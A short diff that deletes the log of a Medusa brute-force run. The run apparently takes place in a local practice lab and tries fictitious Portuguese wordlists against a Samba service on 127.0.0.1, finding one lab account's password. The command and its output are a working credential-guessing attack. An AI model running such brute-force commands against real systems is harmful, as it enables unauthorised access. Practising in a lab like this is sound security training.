@@ -1,6 +1,0 @@
-$ medusa -h 127.0.0.1 -U /lab/wordlists/usuarios-ficticios.txt -P /lab/wordlists/senhas-ficticias.txt -M smbnt -t 2 -v 4   # dentro do Kali userland (proot), alvo Samba 127.0.0.1:445
-Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
-
-2026-12-19 16:22:41 ACCOUNT FOUND: [smbnt] Host: 127.0.0.1 User: aluno.lab Password: lab123 [SUCCESS (ADMIN$ - Share Unavailable)]
-EXIT_CODE: 0
-TEMPO_TOTAL_SEGUNDOS: 0
